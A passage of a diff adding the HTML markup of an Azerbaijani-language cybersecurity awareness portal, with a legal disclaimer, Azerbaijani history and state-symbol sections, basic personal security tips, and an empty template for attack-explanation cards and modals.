@@ -1,0 +1,996 @@
+<!DOCTYPE html>
+<html lang="az" class="dark">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KiberAz | Etik Hakerlik və Kibertəhlükəsizlik Portalı</title>
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- Google Fonts: Inter & JetBrains Mono -->
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+    <!-- Lucide Icons -->
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                        mono: ['JetBrains Mono', 'monospace'],
+                    },
+                    colors: {
+                        cyber: {
+                            green: '#10b981',
+                            blue: '#0ea5e9',
+                            dark: '#090d16',
+                            card: '#111827'
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+</head>
+<body class="bg-slate-50 text-slate-900 dark:bg-[#090d16] dark:text-slate-100 transition-colors duration-300 font-sans antialiased selection:bg-emerald-500 selection:text-white">
+
+    <!-- Rəsmi Maarifləndirmə və Hüquqi Xəbərdarlıq Banneri -->
+    <div class="bg-amber-500/10 border-b border-amber-500/30 text-amber-800 dark:text-amber-300 px-4 py-2.5 text-xs sm:text-sm">
+        <div class="max-w-7xl mx-auto flex flex-col sm:flex-row items-center justify-between gap-2 text-center sm:text-left">
+            <div class="flex items-center gap-2">
+                <i data-lucide="shield-alert" class="w-5 h-5 text-amber-600 dark:text-amber-400 shrink-0"></i>
+                <span>
+                    <strong>DİQQƏT:</strong> Bu platforma <strong>yalnız maarifləndirici və tədris</strong> məqsədi daşıyır. Azərbaycan Respublikasının qanunvericiliyinə əsasən, icazəsiz kiber müdaxilələr cinayət məsuliyyəti yaradır.
+                </span>
+            </div>
+            <button onclick="openDisclaimerModal()" class="underline font-semibold hover:text-amber-600 dark:hover:text-amber-200 shrink-0">
+                Ətraflı oxu
+            </button>
+        </div>
+    </div>
+
+    <!-- Naviqasiya Paneli -->
+    <header class="sticky top-0 z-40 backdrop-blur-md bg-white/80 dark:bg-[#090d16]/85 border-b border-slate-200 dark:border-slate-800">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex items-center justify-between h-16">
+                <!-- Loqo -->
+                <div class="flex items-center gap-2.5 cursor-pointer" onclick="window.scrollTo({top: 0, behavior: 'smooth'})">
+                    <div class="w-10 h-10 rounded-xl bg-gradient-to-tr from-emerald-600 to-sky-600 flex items-center justify-center text-white shadow-lg shadow-emerald-500/20">
+                        <i data-lucide="terminal" class="w-6 h-6"></i>
+                    </div>
+                    <div>
+                        <span class="font-extrabold text-xl tracking-tight">Kiber<span class="text-emerald-500">Az</span></span>
+                        <span class="block text-[10px] font-mono uppercase tracking-widest text-slate-500 dark:text-slate-400">Maarifləndirmə Mərkəzi</span>
+                    </div>
+                </div>
+
+                <!-- Masaüstü Menyu -->
+                <nav class="hidden md:flex items-center gap-6 text-sm font-medium">
+                    <a href="#esas" class="hover:text-emerald-500 transition-colors">Əsas Səhifə</a>
+                    <a href="#tarix" class="hover:text-emerald-500 transition-colors">Azərbaycan Tarixi</a>
+                    <a href="#hack-usullari" class="hover:text-emerald-500 transition-colors">Kiberhücum Növləri</a>
+                    <a href="#qorunma" class="hover:text-emerald-500 transition-colors">Müdafiə Qaydaları</a>
+                </nav>
+
+                <!-- Sağ İdarəetmə Düymələri (Ağ / Qara Tema Keçidi) -->
+                <div class="flex items-center gap-3">
+                    <button id="themeToggle" aria-label="Temanı dəyiş" class="flex items-center gap-2 px-3.5 py-2 rounded-xl bg-slate-200/80 dark:bg-slate-800 hover:bg-slate-300 dark:hover:bg-slate-700 text-slate-800 dark:text-slate-200 text-xs sm:text-sm font-semibold transition-all shadow-sm">
+                        <i id="themeIconSun" data-lucide="sun" class="w-4 h-4 text-amber-500 hidden dark:block"></i>
+                        <i id="themeIconMoon" data-lucide="moon" class="w-4 h-4 text-slate-700 block dark:hidden"></i>
+                        <span id="themeText" class="hidden sm:inline">Ağ Rejim</span>
+                    </button>
+
+                    <!-- Mobil Menyu Düyməsi -->
+                    <button id="mobileMenuBtn" class="md:hidden p-2 rounded-xl bg-slate-200/80 dark:bg-slate-800 text-slate-800 dark:text-slate-200">
+                        <i data-lucide="menu" class="w-5 h-5"></i>
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Mobil Açılan Menyu -->
+        <div id="mobileMenu" class="hidden md:hidden border-t border-slate-200 dark:border-slate-800 bg-white dark:bg-[#090d16] px-4 py-3 space-y-2 text-sm font-medium">
+            <a href="#esas" onclick="toggleMobileMenu()" class="block py-2 px-3 rounded-lg hover:bg-slate-100 dark:hover:bg-slate-800">Əsas Səhifə</a>
+            <a href="#tarix" onclick="toggleMobileMenu()" class="block py-2 px-3 rounded-lg hover:bg-slate-100 dark:hover:bg-slate-800">Azərbaycan Tarixi və Xalqımız</a>
+            <a href="#hack-usullari" onclick="toggleMobileMenu()" class="block py-2 px-3 rounded-lg hover:bg-slate-100 dark:hover:bg-slate-800">Kiberhücum Növləri</a>
+            <a href="#qorunma" onclick="toggleMobileMenu()" class="block py-2 px-3 rounded-lg hover:bg-slate-100 dark:hover:bg-slate-800">Müdafiə Qaydaları</a>
+        </div>
+    </header>
+
+    <!-- Hero (Giriş) Bölməsi -->
+    <section id="esas" class="relative overflow-hidden py-16 sm:py-24">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 relative z-10">
+            <div class="text-center max-w-3xl mx-auto">
+                <div class="inline-flex items-center gap-2 px-3 py-1.5 rounded-full bg-emerald-500/10 border border-emerald-500/20 text-emerald-600 dark:text-emerald-400 text-xs font-mono mb-6">
+                    <span class="w-2 h-2 rounded-full bg-emerald-500 animate-pulse"></span>
+                    ETİK HAKERLİK VƏ RƏQƏMSAL TƏHLÜKƏSİZLİK
+                </div>
+                <h1 class="text-3xl sm:text-5xl lg:text-6xl font-extrabold tracking-tight leading-tight mb-6">
+                    Kiber Dünyanı Anla, <br class="hidden sm:inline">
+                    <span class="text-transparent bg-clip-text bg-gradient-to-r from-emerald-500 to-sky-500">Məlumatlarını Qoru!</span>
+                </h1>
+                <p class="text-base sm:text-lg text-slate-600 dark:text-slate-400 mb-8 leading-relaxed">
+                    Müasir dövrdə kiberhücumların necə həyata keçirildiyini öyrənmək, onlardan qorunmağın ilk və ən vacib addımıdır. Bu portal Azərbaycan gənclərini və istifadəçilərini kibertəhlükəsizlik sahəsində maarifləndirmək üçün yaradılmışdır.
+                </p>
+                <div class="flex flex-col sm:flex-row items-center justify-center gap-4">
+                    <a href="#hack-usullari" class="w-full sm:w-auto px-6 py-3.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-semibold shadow-lg shadow-emerald-600/25 transition-all flex items-center justify-center gap-2">
+                        <i data-lucide="cpu" class="w-5 h-5"></i>
+                        Hücum Texnikalarını Öyrən
+                    </a>
+                    <a href="#tarix" class="w-full sm:w-auto px-6 py-3.5 rounded-xl bg-white dark:bg-slate-800 border border-slate-300 dark:border-slate-700 hover:border-emerald-500 font-semibold transition-all flex items-center justify-center gap-2">
+                        <i data-lucide="landmark" class="w-5 h-5 text-sky-500"></i>
+                        Azərbaycan Tarixi
+                    </a>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Əsas Ekranda Küncdə Sabit Məhəmməd Əmin Rəsulzadə Fotosu -->
+    <div id="rasulzadeCornerWidget" class="fixed bottom-4 right-4 z-30 flex items-center gap-3 p-2.5 pr-4 rounded-2xl bg-white/95 dark:bg-[#111827]/95 backdrop-blur-md border border-slate-300 dark:border-slate-700 shadow-2xl max-w-[280px] sm:max-w-[320px] transition-all hover:scale-[1.02]">
+        <div class="w-14 h-14 sm:w-16 sm:h-16 rounded-xl overflow-hidden shrink-0 border-2 border-emerald-500 shadow-sm bg-slate-800">
+            <img 
+                src="https://upload.wikimedia.org/wikipedia/commons/5/5d/Mammad_Amin_Rasulzade.jpg" 
+                alt="Məhəmməd Əmin Rəsulzadə" 
+                class="w-full h-full object-cover object-top"
+                onerror="this.onerror=null; this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/a/a9/Mammad_Amin_Rasulzade_%281918%29.jpg/440px-Mammad_Amin_Rasulzade_%281918%29.jpg';"
+            />
+        </div>
+        <div class="min-w-0">
+            <p class="text-xs sm:text-sm font-extrabold text-slate-900 dark:text-white truncate">
+                Məhəmməd Əmin Rəsulzadə
+            </p>
+            <p class="text-[10px] sm:text-xs italic text-slate-600 dark:text-slate-300 leading-tight mt-0.5">
+                “Bir kərə yüksələn bayraq bir daha enməz!”
+            </p>
+        </div>
+    </div>
+
+    <!-- Azərbaycan Dövləti və Xalqının Tarixi Bölməsi -->
+    <section id="tarix" class="py-16 bg-slate-100/70 dark:bg-slate-900/40 border-y border-slate-200 dark:border-slate-800/80">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex flex-col lg:flex-row items-start justify-between gap-10">
+                <!-- Sol Tərəf: Başlıq və Ümumi Məlumat -->
+                <div class="lg:w-5/12">
+                    <div class="flex items-center gap-2 text-sky-600 dark:text-sky-400 font-semibold text-sm mb-3">
+                        <i data-lucide="flag" class="w-4 h-4"></i>
+                        <span>MİLLİ KİMLİK VƏ DÖVLƏTÇİLİK</span>
+                    </div>
+                    <h2 class="text-2xl sm:text-4xl font-bold mb-4 leading-snug">
+                        Azərbaycan Dövləti və Xalqının Şanlı Tarixi
+                    </h2>
+                    <p class="text-slate-600 dark:text-slate-400 text-sm sm:text-base leading-relaxed mb-6">
+                        Hər bir kiber mütəxəssis öz vətəninin tarixini, mədəniyyətini və dövlətçilik ənənələrini dərindən bilməlidir. Azərbaycan xalqı minilliklər boyu zəngin dövlətçilik tarixi yaratmış, elm, mədəniyyət və qəhrəmanlıq nümunələri ilə dünya tarixində özünəməxsus yer tutmuşdur.
+                    </p>
+                    <!-- Azərbaycan Bayrağı Rənglərində Dekorativ Zolaq -->
+                    <div class="h-2 w-full rounded-full overflow-hidden flex shadow-sm mb-6">
+                        <div class="w-1/3 bg-[#00b5e2]"></div>
+                        <div class="w-1/3 bg-[#ef3340]"></div>
+                        <div class="w-1/3 bg-[#509e2f]"></div>
+                    </div>
+                    <div class="p-4 rounded-2xl bg-white dark:bg-slate-800/80 border border-slate-200 dark:border-slate-700 text-sm">
+                        <p class="font-medium text-slate-800 dark:text-slate-200">
+                            "Vətəni qorumaq təkcə sərhədlərdə deyil, həm də rəqəmsal məkanda bilik və elmlə mübarizə aparmaqdır."
+                        </p>
+                    </div>
+                </div>
+
+                <!-- Sağ Tərəf: Tarixi Mərhələlər Kartları -->
+                <div class="lg:w-7/12 grid grid-cols-1 sm:grid-cols-2 gap-4">
+                    <div onclick="openHistoryModal('qedim')" class="cursor-pointer p-5 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 shadow-sm hover:border-sky-500/70 hover:shadow-lg transition-all group">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-sky-500/10 text-sky-600 dark:text-sky-400">Qədim Dövr</span>
+                            <span class="text-xs text-sky-600 dark:text-sky-400 font-semibold flex items-center gap-1 group-hover:translate-x-0.5 transition-transform">
+                                Ətraflı aç <i data-lucide="arrow-up-right" class="w-3.5 h-3.5"></i>
+                            </span>
+                        </div>
+                        <h3 class="text-lg font-bold mt-3 mb-2 group-hover:text-sky-500 transition-colors">Manna, Atropatena və Albaniya</h3>
+                        <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 leading-relaxed">
+                            E.ə. IX əsrdə yaranan Manna dövləti, daha sonra Atropatena və Qafqaz Albaniyası Azərbaycan ərazisində qədim dövlətçilik ənənələrinin əsasını qoymuşdur.
+                        </p>
+                    </div>
+
+                    <div onclick="openHistoryModal('orta')" class="cursor-pointer p-5 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 shadow-sm hover:border-red-500/70 hover:shadow-lg transition-all group">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-red-500/10 text-red-600 dark:text-red-400">Orta Əsrlər</span>
+                            <span class="text-xs text-red-600 dark:text-red-400 font-semibold flex items-center gap-1 group-hover:translate-x-0.5 transition-transform">
+                                Ətraflı aç <i data-lucide="arrow-up-right" class="w-3.5 h-3.5"></i>
+                            </span>
+                        </div>
+                        <h3 class="text-lg font-bold mt-3 mb-2 group-hover:text-red-500 transition-colors">Şirvanşahlar və Səfəvilər İmperiyası</h3>
+                        <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 leading-relaxed">
+                            Min ilə yaxın mövcud olmuş Şirvanşahlar dövləti və Şah İsmayıl Xətai tərəfindən vahid Azərbaycan torpaqlarını birləşdirən qüdrətli Səfəvilər imperiyası tariximizin zirvəsidir.
+                        </p>
+                    </div>
+
+                    <div onclick="openHistoryModal('axc')" class="cursor-pointer p-5 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 shadow-sm hover:border-emerald-500/70 hover:shadow-lg transition-all group">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-emerald-500/10 text-emerald-600 dark:text-emerald-400">28 May 1918</span>
+                            <span class="text-xs text-emerald-600 dark:text-emerald-400 font-semibold flex items-center gap-1 group-hover:translate-x-0.5 transition-transform">
+                                Ətraflı aç <i data-lucide="arrow-up-right" class="w-3.5 h-3.5"></i>
+                            </span>
+                        </div>
+                        <h3 class="text-lg font-bold mt-3 mb-2 group-hover:text-emerald-500 transition-colors">Azərbaycan Xalq Cümhuriyyəti</h3>
+                        <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 leading-relaxed">
+                            Müsəlman Şərqində ilk demokratik, hüquqi və dünyəvi respublika olan AXC xalqımıza azadlıq, üçrəngli bayraq və müasir dövlət institutları bəxş etdi.
+                        </p>
+                    </div>
+
+                    <div onclick="openHistoryModal('zefer')" class="cursor-pointer p-5 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800 shadow-sm hover:border-amber-500/70 hover:shadow-lg transition-all group">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-amber-500/10 text-amber-600 dark:text-amber-400">Müasir Dövr</span>
+                            <span class="text-xs text-amber-600 dark:text-amber-400 font-semibold flex items-center gap-1 group-hover:translate-x-0.5 transition-transform">
+                                Ətraflı aç <i data-lucide="arrow-up-right" class="w-3.5 h-3.5"></i>
+                            </span>
+                        </div>
+                        <h3 class="text-lg font-bold mt-3 mb-2 group-hover:text-amber-500 transition-colors">Müstəqillik və Zəfər Tarixi</h3>
+                        <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 leading-relaxed">
+                            1991-ci ildə bərpa edilən dövlət müstəqilliyimiz və 2020-ci il 44 günlük Vətən müharibəsində qazanılan şanlı Zəfər ərazi bütövlüyümüzü və suverenliyimizi tam bərpa etdi.
+                        </p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Günümüzdə Hack İşlərinin Necə Edildiyi Haqqında Bölmə -->
+    <section id="hack-usullari" class="py-16 sm:py-24">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="text-center max-w-3xl mx-auto mb-12">
+                <span class="text-emerald-600 dark:text-emerald-400 font-mono text-xs uppercase tracking-widest font-semibold">TEXNİKİ ANALİZ VƏ MAARİFLƏNDİRMƏ</span>
+                <h2 class="text-2xl sm:text-4xl font-bold mt-2 mb-4">Müasir Kiberhücumlar Necə Həyata Keçirilir?</h2>
+                <p class="text-slate-600 dark:text-slate-400 text-sm sm:text-base">
+                    Hər bir hücum üsulunun işləmə mexanizmini dərindən öyrənmək üçün müvafiq kartın üzərindəki <strong>"Necə Edilir? (Ətraflı Aç)"</strong> düyməsinə klikləyin. Açılan yeni pəncərədə addım-addım texniki izah və qorunma üsulları təqdim olunur.
+                </p>
+            </div>
+
+            <!-- Kateqoriya Filtrləri -->
+            <div class="flex flex-wrap items-center justify-center gap-2 mb-10" id="filterButtons">
+                <button onclick="filterCards('all')" data-filter="all" class="filter-btn active px-4 py-2 rounded-xl text-xs sm:text-sm font-semibold bg-emerald-600 text-white transition-all">
+                    Hamısı
+                </button>
+                <button onclick="filterCards('sosial')" data-filter="sosial" class="filter-btn px-4 py-2 rounded-xl text-xs sm:text-sm font-semibold bg-slate-200 dark:bg-slate-800 hover:bg-emerald-500/20 transition-all">
+                    Sosial Mühəndislik
+                </button>
+                <button onclick="filterCards('veb')" data-filter="veb" class="filter-btn px-4 py-2 rounded-xl text-xs sm:text-sm font-semibold bg-slate-200 dark:bg-slate-800 hover:bg-emerald-500/20 transition-all">
+                    Veb Boşluqları
+                </button>
+                <button onclick="filterCards('sebeke')" data-filter="sebeke" class="filter-btn px-4 py-2 rounded-xl text-xs sm:text-sm font-semibold bg-slate-200 dark:bg-slate-800 hover:bg-emerald-500/20 transition-all">
+                    Şəbəkə və Zərərli Proqramlar
+                </button>
+            </div>
+
+            <!-- Kiberhücum Kartları Şəbəkəsi -->
+            <div id="hackCardsGrid" class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+                <!-- Kartlar JavaScript vasitəsilə dinamik olaraq doldurulacaq -->
+            </div>
+        </div>
+    </section>
+
+    <!-- Ümumi Qorunma Qaydaları Bölməsi -->
+    <section id="qorunma" class="py-16 bg-slate-100/70 dark:bg-slate-900/40 border-t border-slate-200 dark:border-slate-800">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="max-w-3xl mx-auto text-center mb-12">
+                <h2 class="text-2xl sm:text-3xl font-bold mb-3">Rəqəmsal Təhlükəsizlik Üçün 4 Qızıl Qayda</h2>
+                <p class="text-slate-600 dark:text-slate-400 text-sm sm:text-base">
+                    Kiberhücumların 90%-dən çoxu sadə istifadəçi səhvlərindən qaynaqlanır. Özünüzü qorumaq üçün bu qaydalara əməl edin:
+                </p>
+            </div>
+
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-5">
+                <div class="p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800">
+                    <div class="w-11 h-11 rounded-xl bg-emerald-500/10 text-emerald-500 flex items-center justify-center mb-4">
+                        <i data-lucide="key-round" class="w-6 h-6"></i>
+                    </div>
+                    <h3 class="font-bold text-base mb-2">2FA (İki Faktorlu Təsdiq)</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400">
+                        Bütün sosial şəbəkə və bank hesablarınızda SMS əvəzinə Authenticator tətbiqləri ilə 2FA aktiv edin.
+                    </p>
+                </div>
+
+                <div class="p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800">
+                    <div class="w-11 h-11 rounded-xl bg-sky-500/10 text-sky-500 flex items-center justify-center mb-4">
+                        <i data-lucide="link-2-off" class="w-6 h-6"></i>
+                    </div>
+                    <h3 class="font-bold text-base mb-2">Linkləri Yoxlayın</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400">
+                        "Hədiyyə qazandınız" və ya "Hesabınız bağlanır" kimi mesajlardakı domen adlarını diqqətlə yoxlayın.
+                    </p>
+                </div>
+
+                <div class="p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800">
+                    <div class="w-11 h-11 rounded-xl bg-purple-500/10 text-purple-500 flex items-center justify-center mb-4">
+                        <i data-lucide="refresh-cw" class="w-6 h-6"></i>
+                    </div>
+                    <h3 class="font-bold text-base mb-2">Sistem Yeniləmələri</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400">
+                        Telefon və kompüter əməliyyat sistemlərini vaxtında yeniləyin ki, məlum boşluqlar bağlansın.
+                    </p>
+                </div>
+
+                <div class="p-6 rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-800">
+                    <div class="w-11 h-11 rounded-xl bg-amber-500/10 text-amber-500 flex items-center justify-center mb-4">
+                        <i data-lucide="wifi-off" class="w-6 h-6"></i>
+                    </div>
+                    <h3 class="font-bold text-base mb-2">İctimai Wi-Fi Ehtiyatı</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400">
+                        Açıq və şifrəsiz Wi-Fi şəbəkələrində bank əməliyyatları etməyin və etibarlı VPN istifadə edin.
+                    </p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Dövlət Rəmzləri və Məhəmməd Əmin Rəsulzadə Bölməsi -->
+    <section id="dovlet-remzleri" class="py-16 bg-white dark:bg-[#0b101d] border-t border-slate-200 dark:border-slate-800">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="text-center max-w-2xl mx-auto mb-12">
+                <span class="text-sky-600 dark:text-sky-400 font-mono text-xs uppercase tracking-widest font-semibold">MİLLİ DƏYƏRLƏRİMİZ</span>
+                <h2 class="text-2xl sm:text-3xl font-bold mt-2">Azərbaycan Respublikasının Dövlət Rəmzləri və Cümhuriyyət Qurucumuz</h2>
+            </div>
+
+            <!-- Bayraq və Gerb Kartları -->
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-8 items-center max-w-4xl mx-auto mb-12">
+                <!-- Azərbaycan Dövlət Bayrağı (SVG) -->
+                <div class="p-6 rounded-2xl bg-slate-50 dark:bg-[#111827] border border-slate-200 dark:border-slate-800 flex flex-col items-center text-center shadow-sm">
+                    <div class="w-full max-w-[280px] aspect-[2/1] rounded-xl overflow-hidden shadow-md border border-slate-300 dark:border-slate-700 mb-4">
+                        <svg viewBox="0 0 1200 600" class="w-full h-full block" xmlns="http://www.w3.org/2000/svg">
+                            <rect width="1200" height="200" fill="#00b5e2"/>
+                            <rect y="200" width="1200" height="200" fill="#ef3340"/>
+                            <rect y="400" width="1200" height="200" fill="#509e2f"/>
+                            <circle cx="570" cy="300" r="90" fill="#ffffff"/>
+                            <circle cx="590" cy="300" r="75" fill="#ef3340"/>
+                            <polygon fill="#ffffff" points="680,250 693.4,282.3 725.7,268.9 712.3,301.2 744.6,314.6 712.3,328 725.7,360.3 693.4,346.9 680,379.2 666.6,346.9 634.3,360.3 647.7,328 615.4,314.6 647.7,301.2 634.3,268.9 666.6,282.3" transform="translate(0, -14.6)"/>
+                        </svg>
+                    </div>
+                    <h3 class="text-lg font-bold">Azərbaycan Respublikasının Dövlət Bayrağı</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 mt-1">
+                        Türkçülük, müasirlik və islam mədəniyyətinin rəmzi olan üçrəngli müqəddəs bayrağımız.
+                    </p>
+                </div>
+
+                <!-- Azərbaycan Dövlət Gerbi -->
+                <div class="p-6 rounded-2xl bg-slate-50 dark:bg-[#111827] border border-slate-200 dark:border-slate-800 flex flex-col items-center text-center shadow-sm">
+                    <div class="w-36 h-36 sm:w-40 sm:h-40 rounded-full bg-white dark:bg-slate-900 p-3 shadow-md border border-slate-200 dark:border-slate-700 flex items-center justify-center mb-4">
+                        <img 
+                            src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/6b/Emblem_of_Azerbaijan.svg/512px-Emblem_of_Azerbaijan.svg.png" 
+                            alt="Azərbaycan Respublikasının Dövlət Gerbi" 
+                            class="w-full h-full object-contain"
+                            onerror="this.onerror=null; this.src='https://placehold.co/200x200/0f172a/10b981?text=AZ+GERB';"
+                        />
+                    </div>
+                    <h3 class="text-lg font-bold">Azərbaycan Respublikasının Dövlət Gerbi</h3>
+                    <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 mt-1">
+                        Odlar Yurdunun müstəqilliyini, birliyini və əbədi dövlətçiliyini tərənnüm edən rəsmi dövlət nişanı.
+                    </p>
+                </div>
+            </div>
+
+            <!-- Məhəmməd Əmin Rəsulzadə Portreti və Kəlamı -->
+            <div class="max-w-3xl mx-auto p-6 sm:p-8 rounded-3xl bg-gradient-to-br from-slate-100 to-slate-200/70 dark:from-[#111827] dark:to-slate-900 border border-slate-300 dark:border-slate-700/80 shadow-lg flex flex-col sm:flex-row items-center gap-6 text-center sm:text-left">
+                <div class="w-32 h-32 sm:w-36 sm:h-36 rounded-2xl overflow-hidden shrink-0 border-2 border-emerald-500/60 shadow-md bg-slate-800">
+                    <img 
+                        src="https://upload.wikimedia.org/wikipedia/commons/5/5d/Mammad_Amin_Rasulzade.jpg" 
+                        alt="Məhəmməd Əmin Rəsulzadə" 
+                        class="w-full h-full object-cover object-top"
+                        onerror="this.onerror=null; this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/a/a9/Mammad_Amin_Rasulzade_%281918%29.jpg/440px-Mammad_Amin_Rasulzade_%281918%29.jpg';"
+                    />
+                </div>
+                <div>
+                    <span class="inline-block text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-emerald-500/15 text-emerald-700 dark:text-emerald-400 mb-2">
+                        1884 — 1955 | Cümhuriyyət Banisi
+                    </span>
+                    <h3 class="text-xl sm:text-2xl font-extrabold mb-2">Məhəmməd Əmin Rəsulzadə</h3>
+                    <blockquote class="text-sm sm:text-base italic font-medium text-slate-700 dark:text-slate-300 mb-2">
+                        “Bir kərə yüksələn bayraq bir daha enməz!”
+                    </blockquote>
+                    <p class="text-xs text-slate-500 dark:text-slate-400">
+                        Azərbaycan Xalq Cümhuriyyətinin qurucusu və Milli Şuranın sədri.
+                    </p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Alt Hissə (Footer) -->
+    <footer class="border-t border-slate-200 dark:border-slate-800 py-10 text-center text-xs sm:text-sm text-slate-500 dark:text-slate-400">
+        <div class="max-w-7xl mx-auto px-4">
+            <p class="font-semibold text-slate-700 dark:text-slate-300 mb-2">
+                KiberAz — Azərbaycan Kibertəhlükəsizlik Maarifləndirmə Portalı
+            </p>
+            <p class="max-w-2xl mx-auto mb-4">
+                Bu veb-saytdakı bütün məlumatlar yalnız təhsil, analiz və kibertəhlükəsizlik mədəniyyətinin yüksəldilməsi məqsədilə paylaşılmışdır. Zərərli məqsədlərlə istifadə qəti qadağandır.
+            </p>
+            <p>&copy; 2026 KiberAz. Bütün hüquqlar qorunur.</p>
+        </div>
+    </footer>
+
+    <!-- HƏR BİR HACK ÜSULU ÜÇÜN AÇILAN YENİ ƏTRAFLI HİSSƏ (MODAL) -->
+    <div id="hackDetailModal" class="fixed inset-0 z-50 hidden items-center justify-center p-3 sm:p-6 bg-black/75 backdrop-blur-sm overflow-y-auto">
+        <div class="relative w-full max-w-3xl rounded-2xl bg-white dark:bg-[#111827] border border-slate-200 dark:border-slate-700 shadow-2xl overflow-hidden my-auto">
+            <div class="flex items-center justify-between px-6 py-4 border-b border-slate-200 dark:border-slate-800 bg-slate-50 dark:bg-slate-900/80">
+                <div class="flex items-center gap-3">
+                    <span id="modalBadge" class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-emerald-500/15 text-emerald-600 dark:text-emerald-400">Kateqoriya</span>
+                    <span id="modalRisk" class="px-2.5 py-1 rounded-md text-xs font-semibold bg-red-500/15 text-red-600 dark:text-red-400">Təhlükə: Yüksək</span>
+                </div>
+                <button onclick="closeHackModal()" class="p-2 rounded-xl hover:bg-slate-200 dark:hover:bg-slate-800 transition-colors" aria-label="Bağla">
+                    <i data-lucide="x" class="w-5 h-5"></i>
+                </button>
+            </div>
+
+            <div class="p-6 max-h-[78vh] overflow-y-auto space-y-6">
+                <div>
+                    <h3 id="modalTitle" class="text-2xl sm:text-3xl font-extrabold mb-2">Hücumun Adı</h3>
+                    <p id="modalSummary" class="text-slate-600 dark:text-slate-300 text-sm sm:text-base leading-relaxed">
+                        Qısa təsvir...
+                    </p>
+                </div>
+
+                <div class="p-5 rounded-2xl bg-slate-100 dark:bg-[#090d16] border border-slate-200 dark:border-slate-800">
+                    <h4 class="font-bold text-base sm:text-lg flex items-center gap-2 text-emerald-600 dark:text-emerald-400 mb-3">
+                        <i data-lucide="terminal-square" class="w-5 h-5"></i>
+                        Bu Hücum Necə Həyata Keçirilir? (Addım-addım)
+                    </h4>
+                    <ol id="modalSteps" class="list-decimal list-inside space-y-2.5 text-sm text-slate-700 dark:text-slate-300 leading-relaxed"></ol>
+                </div>
+
+                <div>
+                    <h4 class="font-bold text-sm uppercase tracking-wider text-slate-500 dark:text-slate-400 mb-2 flex items-center gap-2">
+                        <i data-lucide="code-2" class="w-4 h-4"></i>
+                        Texniki Mexanizm Nümunəsi (Maarifləndirici)
+                    </h4>
+                    <pre class="p-4 rounded-xl bg-slate-900 text-emerald-400 font-mono text-xs sm:text-sm overflow-x-auto border border-slate-700"><code id="modalCode"></code></pre>
+                </div>
+
+                <div class="p-5 rounded-2xl bg-sky-500/10 border border-sky-500/20">
+                    <h4 class="font-bold text-base flex items-center gap-2 text-sky-700 dark:text-sky-400 mb-2">
+                        <i data-lucide="shield-check" class="w-5 h-5"></i>
+                        Bu Hücumdan Necə Qorunmaq Olar?
+                    </h4>
+                    <ul id="modalDefense" class="list-disc list-inside space-y-1.5 text-sm text-slate-700 dark:text-slate-300"></ul>
+                </div>
+            </div>
+
+            <div class="px-6 py-4 border-t border-slate-200 dark:border-slate-800 bg-slate-50 dark:bg-slate-900/80 flex justify-end">
+                <button onclick="closeHackModal()" class="px-5 py-2.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-semibold text-sm transition-all">
+                    Anladım, Bağla
+                </button>
